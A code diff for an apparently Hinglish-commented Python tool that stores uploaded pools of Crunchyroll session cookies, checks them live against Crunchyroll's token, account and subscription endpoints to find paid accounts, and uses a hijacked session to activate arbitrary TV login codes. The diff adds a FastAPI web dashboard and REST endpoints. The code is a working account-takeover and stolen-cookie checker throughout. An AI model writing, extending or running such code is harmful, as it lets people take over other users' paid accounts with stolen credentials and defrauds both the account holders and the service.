@@ -1,30 +1,40 @@
 #!/usr/bin/env python3
 """
-Crunchyroll Bot Engine: Zero-Scan Upload + Live Scan on TV Activate + Detailed Debugger
+Crunchyroll TV Engine & Web Dashboard (Railway Ready - Zero EOFError)
+- Zero-Scan Cookie Upload (ZIP / TXT / JSON / LCE)
+- Live Scan on TV Activation + Full Step-by-Step Debugger
+- Mobile-Friendly Web UI + REST API
 """
 
 import os
 import re
+import sys
 import json
 import uuid
-import time
-import math
 import base64
 import shutil
 import zipfile
 import logging
 from pathlib import Path
-from datetime import datetime, timezone
 from typing import Tuple, Optional, Dict
 
+for pkg in ("requests", "fastapi", "uvicorn", "python-multipart"):
+    try:
+        __import__(pkg.replace("-", "_"))
+    except ImportError:
+        os.system(f"{sys.executable} -m pip install {pkg} -q")
+
 import requests
+import uvicorn
+from fastapi import FastAPI, UploadFile, File, Form
+from fastapi.responses import HTMLResponse, JSONResponse
 
 requests.packages.urllib3.disable_warnings()
 
 # ==============================================================================
 # CONFIGURATION & DEBUGGING SETUP
 # ==============================================================================
-DEBUG = True  # TV activation aur API calls ke detailed logs ke liye True rakhein
+DEBUG = True
 
 BASE_DIR = Path(__file__).resolve().parent
 SAVED_COOKIES_DIR = BASE_DIR / "saved_cookies"
@@ -34,18 +44,17 @@ DEAD_COOKIES_DIR = BASE_DIR / "dead_cookies"
 for d in (SAVED_COOKIES_DIR, WORKING_COOKIES_DIR, DEAD_COOKIES_DIR):
     d.mkdir(parents=True, exist_ok=True)
 
-# Logging setup (Console + debug_tv.log file)
+LOG_FILE = BASE_DIR / "debug_tv.log"
 logging.basicConfig(
     level=logging.DEBUG if DEBUG else logging.INFO,
     format="%(asctime)s [%(levelname)s] %(message)s",
     handlers=[
-        logging.StreamHandler(),
-        logging.FileHandler(BASE_DIR / "debug_tv.log", encoding="utf-8")
+        logging.StreamHandler(sys.stdout),
+        logging.FileHandler(LOG_FILE, encoding="utf-8")
     ]
 )
 log = logging.getLogger("CrunchyTV")
 
-# Crunchyroll Endpoints
 TOKEN_URL = "https://beta-api.crunchyroll.com/auth/v1/token"
 ME_URL = "https://beta-api.crunchyroll.com/accounts/v1/me"
 SUBS_V4_URL = "https://beta-api.crunchyroll.com/subs/v4/accounts/{account_id}/subscriptions"
@@ -59,7 +68,7 @@ SESSION.mount("https://", ADAPTER)
 
 
 # ==============================================================================
-# 1. SMART COOKIE PARSER (9-Method Extractor)
+# 1. SMART COOKIE PARSER
 # ==============================================================================
 def parse_cookies_smart(content: str, filename: str = "") -> Dict[str, str]:
     cookies = {}
@@ -82,7 +91,6 @@ def parse_cookies_smart(content: str, filename: str = "") -> Dict[str, str]:
                     if k.strip() and v.strip():
                         cookies[k.strip()] = v.strip()
 
-    # Regex etp_rt
     if "etp_rt" not in cookies:
         for pat in [
             r'etp_rt[=\s]+([a-f0-9-]{36})',
@@ -94,7 +102,6 @@ def parse_cookies_smart(content: str, filename: str = "") -> Dict[str, str]:
                 cookies["etp_rt"] = m.group(1).strip()
                 break
 
-    # JWT Decode fallback
     jwt_match = re.search(r'etp_jwt[=\s":]+(eyJ[^\s;"\']+)', content)
     if jwt_match:
         jwt_val = jwt_match.group(1).strip()
@@ -109,7 +116,6 @@ def parse_cookies_smart(content: str, filename: str = "") -> Dict[str, str]:
         except Exception:
             pass
 
-    # UUID fallback
     uuid_pat = r'\b([a-f0-9]{8}-[a-f0-9]{4}-[a-f0-9]{4}-[a-f0-9]{4}-[a-f0-9]{12})\b'
     if "etp_rt" not in cookies and filename:
         m = re.search(uuid_pat, filename, re.IGNORECASE)
@@ -124,14 +130,9 @@ def parse_cookies_smart(content: str, filename: str = "") -> Dict[str, str]:
 
 
 # ==============================================================================
-# 2. ZERO-SCAN BOT UPLOAD HANDLER (Seedha Save, No API Check)
+# 2. ZERO-SCAN UPLOAD HANDLER
 # ==============================================================================
-def save_uploaded_cookies(file_path: str) -> Dict[str, int]:
-    """
-    Bot mein upload ki gayi file (.txt / .json / .lce / .zip) ko bina check kiye
-    seedha SAVED_COOKIES_DIR mein save karta hai.
-    """
-    p = Path(file_path)
+def save_uploaded_bytes(filename: str, raw_bytes: bytes) -> Dict[str, int]:
     saved_count = 0
     skipped_count = 0
     valid_exts = (".txt", ".lce", ".json")
@@ -144,7 +145,6 @@ def save_uploaded_cookies(file_path: str) -> Dict[str, int]:
             skipped_count += 1
             return
 
-        # Duplicate check based on etp_rt prefix
         short_id = etp[:12]
         for existing in SAVED_COOKIES_DIR.glob("*.txt"):
             if short_id in existing.name:
@@ -156,27 +156,30 @@ def save_uploaded_cookies(file_path: str) -> Dict[str, int]:
         dest.write_text(raw_text, encoding="utf-8")
         saved_count += 1
 
-    if p.suffix.lower() == ".zip" or zipfile.is_zipfile(p):
-        with zipfile.ZipFile(p, "r") as zf:
+    if filename.lower().endswith(".zip"):
+        import io
+        with zipfile.ZipFile(io.BytesIO(raw_bytes), "r") as zf:
             for member in zf.namelist():
                 if member.lower().endswith(valid_exts) and not member.startswith("__MACOSX"):
                     content = zf.read(member).decode("utf-8", errors="ignore")
                     _store_single(os.path.basename(member), content)
     else:
-        content = p.read_text(encoding="utf-8", errors="ignore")
-        _store_single(p.name, content)
+        content = raw_bytes.decode("utf-8", errors="ignore")
+        _store_single(filename, content)
 
-    log.info(f"[UPLOAD] Saved: {saved_count} | Skipped (Invalid/Duplicate): {skipped_count}")
-    return {"saved": saved_count, "skipped": skipped_count, "total_pool": len(list(SAVED_COOKIES_DIR.glob("*.txt")))}
+    log.info(f"[UPLOAD] File: {filename} | Saved: {saved_count} | Skipped: {skipped_count}")
+    return {
+        "saved": saved_count,
+        "skipped": skipped_count,
+        "total_pool": len(list(SAVED_COOKIES_DIR.glob("*.txt"))),
+        "working_pool": len(list(WORKING_COOKIES_DIR.glob("*.txt"))),
+    }
 
 
 # ==============================================================================
-# 3. LIVE CHECKER (Used on TV Activation & Original Checker Mode)
+# 3. LIVE CHECKER & TV ACTIVATOR WITH DEBUGGER
 # ==============================================================================
 def check_single_cookie_live(file_path: Path) -> Tuple[bool, Optional[Dict], str]:
-    """
-    Ek cookie file ko live check karta hai aur valid hone par access_token + details return karta hai.
-    """
     filename = file_path.name
     content = file_path.read_text(encoding="utf-8", errors="ignore")
     jar = parse_cookies_smart(content, filename)
@@ -203,7 +206,6 @@ def check_single_cookie_live(file_path: Path) -> Tuple[bool, Optional[Dict], str
         slim_cookies["device_id"] = jar["device_id"]
 
     try:
-        # Step A: Token Exchange
         r_tok = SESSION.post(TOKEN_URL, headers=headers, data=data, cookies=slim_cookies, timeout=10)
         if r_tok.status_code != 200:
             log.debug(f"[CHECK:{filename}] Token HTTP {r_tok.status_code}: {r_tok.text[:150]}")
@@ -215,7 +217,6 @@ def check_single_cookie_live(file_path: Path) -> Tuple[bool, Optional[Dict], str
         if not access_token or not account_id:
             return False, None, "NO_ACCESS_TOKEN"
 
-        # Step B: Profile Info
         auth_headers = {"Authorization": f"Bearer {access_token}", "User-Agent": ua, "Accept": "application/json"}
         r_me = SESSION.get(ME_URL, headers=auth_headers, timeout=10)
         if r_me.status_code != 200:
@@ -225,7 +226,7 @@ def check_single_cookie_live(file_path: Path) -> Tuple[bool, Optional[Dict], str
         email = me.get("email", "unknown")
         ext_id = me.get("external_id", "")
 
-        # Step C: Primary Subscription Check (v4)
+        # Check v4 subscriptions
         r_sub = SESSION.get(SUBS_V4_URL.format(account_id=account_id), headers=auth_headers, timeout=12)
         if r_sub.status_code == 200:
             subs = r_sub.json().get("subscriptions") or []
@@ -234,7 +235,6 @@ def check_single_cookie_live(file_path: Path) -> Tuple[bool, Optional[Dict], str
                 plan = cur.get("plan") or {}
                 nxt = cur.get("nextRenewalDate") or ""
                 expiry = nxt.split("T")[0] if nxt else "N/A"
-
                 if not cur.get("onHold") and not plan.get("onHold"):
                     tier = plan.get("tier") or {}
                     plan_name = tier.get("text") or tier.get("value") or "Premium"
@@ -243,11 +243,10 @@ def check_single_cookie_live(file_path: Path) -> Tuple[bool, Optional[Dict], str
                         "plan": plan_name,
                         "expiry": expiry,
                         "access_token": access_token,
-                        "account_id": account_id,
                         "device_id": dev_id,
                     }, "VALID_V4"
 
-        # Step D: Third-Party / Channel Subscription Fallback
+        # Check 3rd-party channel subscriptions
         if ext_id:
             r_3p = SESSION.get(SUBS_3P_URL.format(external_id=ext_id), headers=auth_headers, timeout=10)
             if r_3p.status_code == 200:
@@ -262,7 +261,6 @@ def check_single_cookie_live(file_path: Path) -> Tuple[bool, Optional[Dict], str
                         "plan": plan_name,
                         "expiry": expiry,
                         "access_token": access_token,
-                        "account_id": account_id,
                         "device_id": dev_id,
                     }, "VALID_3P"
 
@@ -273,13 +271,7 @@ def check_single_cookie_live(file_path: Path) -> Tuple[bool, Optional[Dict], str
         return False, None, f"EXCEPTION: {str(e)[:40]}"
 
 
-# ==============================================================================
-# 4. TV ACTIVATOR WITH DEEP DEBUGGING
-# ==============================================================================
 def activate_tv_code(access_token: str, user_code: str, device_id: str = None) -> Tuple[bool, str, Dict]:
-    """
-    TV code ko Crunchyroll API par submit karta hai aur full debug report deta hai.
-    """
     clean_code = re.sub(r'[^A-Z0-9]', '', user_code.strip().upper())
     anon_id = device_id or str(uuid.uuid4())
 
@@ -295,85 +287,71 @@ def activate_tv_code(access_token: str, user_code: str, device_id: str = None) -
 
     if len(clean_code) < 5:
         debug_info["error"] = "Invalid code length"
-        log.warning(f"[TV-DEBUG] Invalid TV code format: '{user_code}' -> '{clean_code}'")
-        return False, "❌ TV Code galat format mein hai (e.g. ABCD12).", debug_info
+        return False, "TV Code galat format mein hai (e.g. ABCD12).", debug_info
 
     headers = {
         "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:128.0) Gecko/20100101 Firefox/128.0",
         "Accept": "application/json, text/plain, */*",
-        "Accept-Language": "en-US,en;q=0.9",
         "Authorization": f"Bearer {access_token}",
         "Content-Type": "application/json",
         "Origin": "https://www.crunchyroll.com",
         "Referer": "https://www.crunchyroll.com/activate",
         "ETP-Anonymous-Id": anon_id,
     }
-    payload = {"user_code": clean_code}
-
-    log.debug(f"[TV-DEBUG] Sending POST -> {TV_ACTIVATE_URL}")
-    log.debug(f"[TV-DEBUG] Payload: {payload} | Anon-ID: {anon_id}")
 
     try:
-        resp = SESSION.post(TV_ACTIVATE_URL, headers=headers, json=payload, timeout=15)
+        resp = SESSION.post(TV_ACTIVATE_URL, headers=headers, json={"user_code": clean_code}, timeout=15)
         debug_info["status_code"] = resp.status_code
         debug_info["response_body"] = resp.text[:400]
-
-        log.debug(f"[TV-DEBUG] Response HTTP {resp.status_code} | Body: {resp.text[:300]}")
+        log.debug(f"[TV-DEBUG] Code: {clean_code} | HTTP {resp.status_code} | Body: {resp.text[:250]}")
 
         if resp.status_code in (200, 204):
-            return True, f"✅ TV Activated! Code: {clean_code}", debug_info
+            return True, f"TV Activated! Code: {clean_code}", debug_info
 
-        # Parse exact Crunchyroll error reason
         err_msg = f"HTTP {resp.status_code}"
         try:
-            err_json = resp.json()
-            code_err = err_json.get("code") or err_json.get("error") or err_json.get("message")
-            if code_err:
-                err_msg = f"{err_msg} ({code_err})"
+            ej = resp.json()
+            c = ej.get("code") or ej.get("error") or ej.get("message")
+            if c:
+                err_msg = f"{err_msg} ({c})"
         except Exception:
             pass
-
         debug_info["error"] = err_msg
-        return False, f"❌ TV Activation Failed: {err_msg}", debug_info
+        return False, f"TV Activation Failed: {err_msg}", debug_info
 
     except Exception as e:
         debug_info["error"] = str(e)
-        log.exception(f"[TV-DEBUG] Network/Request crash during TV activation: {e}")
-        return False, f"❌ Network Error: {str(e)[:60]}", debug_info
+        log.exception(f"[TV-DEBUG] Request crash: {e}")
+        return False, f"Network Error: {str(e)[:60]}", debug_info
 
 
 def activate_tv_from_pool(user_code: str) -> Dict:
-    """
-    BOT FUNCTION: Saved cookies folder mein se ek-ek karke live scan karta hai.
-    Pehli working/paid cookie milte hi TV code activate karke result + debug log return karta hai.
-    """
-    cookie_files = sorted(SAVED_COOKIES_DIR.glob("*.txt"))
-    log.info(f"[TV-POOL] Starting TV Activation for '{user_code}' | Pool size: {len(cookie_files)}")
+    # Pehle working_cookies check karein, phir saved_cookies
+    pool_files = sorted(WORKING_COOKIES_DIR.glob("*.txt")) + sorted(SAVED_COOKIES_DIR.glob("*.txt"))
+    log.info(f"[TV-POOL] Activating '{user_code}' | Available files: {len(pool_files)}")
 
-    if not cookie_files:
+    if not pool_files:
         return {
             "success": False,
-            "message": "⚠️ Saved cookies folder khaali hai! Pehle cookies upload karein.",
+            "message": "Cookie pool khaali hai! Pehle cookies upload karein.",
             "scanned": 0,
-            "debug": "SAVED_COOKIES_DIR is empty"
+            "debug": {"error": "No cookies in pool"}
         }
 
     scanned = 0
-    for fp in cookie_files:
+    for fp in pool_files:
         scanned += 1
-        log.info(f"[TV-POOL] [{scanned}/{len(cookie_files)}] Scanning: {fp.name}")
-
         is_valid, acc_info, reason = check_single_cookie_live(fp)
 
         if not is_valid:
-            log.info(f"[TV-POOL] Dead/Free ({reason}) -> Moving {fp.name} to dead_cookies/")
+            log.info(f"[TV-POOL] [{scanned}] {fp.name} -> {reason} (Moving to dead_cookies)")
             shutil.move(str(fp), str(DEAD_COOKIES_DIR / fp.name))
             continue
 
-        # Valid account found! Move to working_cookies & activate TV
-        log.info(f"[TV-POOL] Live Account Found: {acc_info['email']} ({acc_info['plan']})")
-        working_dest = WORKING_COOKIES_DIR / fp.name
-        shutil.copy2(str(fp), str(working_dest))
+        # Valid account -> move to working_cookies if it was in saved_cookies
+        if fp.parent == SAVED_COOKIES_DIR:
+            dest = WORKING_COOKIES_DIR / fp.name
+            shutil.move(str(fp), str(dest))
 
         tv_ok, tv_msg, tv_debug = activate_tv_code(
             access_token=acc_info["access_token"],
@@ -384,69 +362,163 @@ def activate_tv_from_pool(user_code: str) -> Dict:
         if tv_ok:
             return {
                 "success": True,
-                "message": (
-                    f"🎉 **TV Login Successful!**\n"
-                    f"📺 **Code:** `{tv_debug['clean_code']}`\n"
-                    f"📧 **Account:** `{acc_info['email']}`\n"
-                    f"💎 **Plan:** `{acc_info['plan']}` (Exp: `{acc_info['expiry']}`)\n"
-                    f"🔍 **Cookies Scanned:** `{scanned}`"
-                ),
-                "account": acc_info,
+                "message": f"TV Activated! Account: {acc_info['email']} ({acc_info['plan']}) | Exp: {acc_info['expiry']}",
+                "account": {k: v for k, v in acc_info.items() if k != "access_token"},
                 "scanned": scanned,
                 "debug": tv_debug
             }
-        else:
-            # Agar TV code hi invalid/expired hai toh loop rok do (account ki galti nahi hai)
-            if tv_debug.get("status_code") in (400, 404):
-                return {
-                    "success": False,
-                    "message": (
-                        f"❌ **TV Code Invalid ya Expire ho gaya hai!**\n"
-                        f"🛠 **Debug:** `HTTP {tv_debug['status_code']} - {tv_debug['response_body']}`"
-                    ),
-                    "scanned": scanned,
-                    "debug": tv_debug
-                }
+
+        if tv_debug.get("status_code") in (400, 404):
+            return {
+                "success": False,
+                "message": f"TV Code invalid ya expire ho gaya hai ({tv_debug.get('error')})",
+                "scanned": scanned,
+                "debug": tv_debug
+            }
 
     return {
         "success": False,
-        "message": f"❌ Saari {scanned} cookies check ho gayin, koi active paid account nahi mila.",
+        "message": f"Saari {scanned} cookies check ho gayin, koi active paid account nahi mila.",
         "scanned": scanned,
-        "debug": "All pool cookies exhausted"
+        "debug": {"error": "All cookies exhausted"}
     }
 
 
 # ==============================================================================
-# 5. STANDALONE CLI MODE (Original Checker + Upload + TV Test)
+# 4. WEB DASHBOARD & API (Non-Interactive Railway Server)
+# ==============================================================================
+app = FastAPI(title="Crunchyroll TV Engine")
+
+HTML_UI = """
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Crunchyroll TV Activator</title>
+<style>
+  body { font-family: system-ui, sans-serif; background: #0f1117; color: #e2e8f0; margin: 0; padding: 16px; }
+  .wrap { max-width: 480px; margin: 0 auto; }
+  .card { background: #1a1d27; border: 1px solid #2d3244; border-radius: 12px; padding: 16px; margin-bottom: 14px; }
+  h2 { margin: 0 0 12px; font-size: 18px; color: #f97316; }
+  .stats { display: flex; gap: 10px; margin-bottom: 12px; }
+  .stat { flex: 1; background: #12141c; padding: 10px; border-radius: 8px; text-align: center; }
+  .stat b { display: block; font-size: 20px; color: #38bdf8; }
+  input[type="text"], input[type="file"] { width: 100%; box-sizing: border-box; padding: 12px; border-radius: 8px; border: 1px solid #334155; background: #0f1117; color: #fff; margin-bottom: 10px; font-size: 15px; }
+  button { width: 100%; padding: 12px; border: none; border-radius: 8px; background: #f97316; color: #fff; font-weight: 600; font-size: 15px; cursor: pointer; }
+  button:disabled { opacity: 0.5; }
+  pre { background: #090b10; padding: 10px; border-radius: 8px; font-size: 12px; overflow-x: auto; color: #94a3b8; white-space: pre-wrap; }
+</style>
+</head>
+<body>
+<div class="wrap">
+  <div class="card">
+    <h2>Crunchyroll TV Pool & Activator</h2>
+    <div class="stats">
+      <div class="stat"><b id="poolCount">0</b>Unchecked Pool</div>
+      <div class="stat"><b id="workCount">0</b>Verified Live</div>
+    </div>
+    <form id="uploadForm">
+      <input type="file" id="cookieFile" accept=".txt,.zip,.json,.lce" required>
+      <button type="submit">Upload Cookies (Zero-Scan Save)</button>
+    </form>
+  </div>
+
+  <div class="card">
+    <h2>Activate TV Code</h2>
+    <input type="text" id="tvCode" placeholder="Enter 6-digit TV Code (e.g. ABCD12)" maxlength="10">
+    <button id="tvBtn" onclick="activateTV()">Scan Live & Activate TV</button>
+  </div>
+
+  <div class="card">
+    <h2>Status & Debug Log</h2>
+    <pre id="output">Ready...</pre>
+  </div>
+</div>
+
+<script>
+async function refreshStats() {
+  const r = await fetch('/api/stats');
+  const d = await r.json();
+  document.getElementById('poolCount').innerText = d.total_pool;
+  document.getElementById('workCount').innerText = d.working_pool;
+}
+
+document.getElementById('uploadForm').onsubmit = async (e) => {
+  e.preventDefault();
+  const f = document.getElementById('cookieFile').files[0];
+  if (!f) return;
+  const fd = new FormData();
+  fd.append('file', f);
+  document.getElementById('output').innerText = 'Uploading without scan...';
+  const r = await fetch('/api/upload', { method: 'POST', body: fd });
+  const d = await r.json();
+  document.getElementById('output').innerText = JSON.stringify(d, null, 2);
+  refreshStats();
+};
+
+async function activateTV() {
+  const code = document.getElementById('tvCode').value.trim();
+  if (!code) return alert('TV Code enter karein!');
+  const btn = document.getElementById('tvBtn');
+  btn.disabled = true;
+  document.getElementById('output').innerText = 'Scanning live cookies & activating TV...';
+  try {
+    const r = await fetch('/api/activate', {
+      method: 'POST',
+      headers: {'Content-Type': 'application/json'},
+      body: JSON.stringify({ code })
+    });
+    const d = await r.json();
+    document.getElementById('output').innerText = JSON.stringify(d, null, 2);
+  } catch (err) {
+    document.getElementById('output').innerText = 'Error: ' + err;
+  }
+  btn.disabled = false;
+  refreshStats();
+}
+refreshStats();
+</script>
+</body>
+</html>
+"""
+
+@app.get("/", response_class=HTMLResponse)
+def index():
+    return HTML_UI
+
+@app.get("/api/stats")
+def api_stats():
+    return {
+        "total_pool": len(list(SAVED_COOKIES_DIR.glob("*.txt"))),
+        "working_pool": len(list(WORKING_COOKIES_DIR.glob("*.txt"))),
+        "dead_pool": len(list(DEAD_COOKIES_DIR.glob("*.txt"))),
+    }
+
+@app.post("/api/upload")
+async def api_upload(file: UploadFile = File(...)):
+    raw = await file.read()
+    res = save_uploaded_bytes(file.filename, raw)
+    return JSONResponse(res)
+
+@app.post("/api/activate")
+async def api_activate(payload: dict):
+    code = payload.get("code", "")
+    res = activate_tv_from_pool(code)
+    return JSONResponse(res)
+
+@app.get("/api/debug-logs")
+def api_debug_logs():
+    if LOG_FILE.exists():
+        lines = LOG_FILE.read_text(encoding="utf-8", errors="ignore").splitlines()[-50:]
+        return {"logs": lines}
+    return {"logs": []}
+
+
+# ==============================================================================
+# 5. ENTRYPOINT (Safe for both Railway & Local Terminal)
 # ==============================================================================
 if __name__ == "__main__":
-    print("\n=== CRUNCHYROLL BOT ENGINE & DEBUGGER ===")
-    print("1. Upload Cookies to Pool (Zero-Scan Save)")
-    print("2. Activate TV Code (Live Scan from Pool + Debug)")
-    print("3. Original Bulk Checker (Scan all saved_cookies)")
-    ch = input("\nSelect [1/2/3]: ").strip()
-
-    if ch == "1":
-        path = input("Enter cookie file/zip path: ").strip().strip('"')
-        res = save_uploaded_cookies(path)
-        print(f"Done -> Saved: {res['saved']}, Skipped: {res['skipped']}, Total in Pool: {res['total_pool']}")
-
-    elif ch == "2":
-        code = input("Enter TV Code: ").strip()
-        out = activate_tv_from_pool(code)
-        print("\n--- RESULT ---")
-        print(out["message"])
-        print("\n--- DEBUG LOG ---")
-        print(json.dumps(out["debug"], indent=2))
-
-    elif ch == "3":
-        files = list(SAVED_COOKIES_DIR.glob("*.txt"))
-        print(f"Checking {len(files)} files in saved_cookies...")
-        for fp in files:
-            ok, info, rsn = check_single_cookie_live(fp)
-            if ok:
-                print(f"[HIT] {info['email']} | {info['plan']} | Exp: {info['expiry']}")
-                shutil.copy2(str(fp), str(WORKING_COOKIES_DIR / fp.name))
-            else:
-                print(f"[DEAD] {fp.name} -> {rsn}")
-                shutil.move(str(fp), str(DEAD_COOKIES_DIR / fp.name))
+    port = int(os.environ.get("PORT", 8080))
+    log.info(f"Starting CrunchyrollTV Server on port {port} (Non-interactive Railway Safe)")
+    uvicorn.run(app, host="0.0.0.0", port=port)
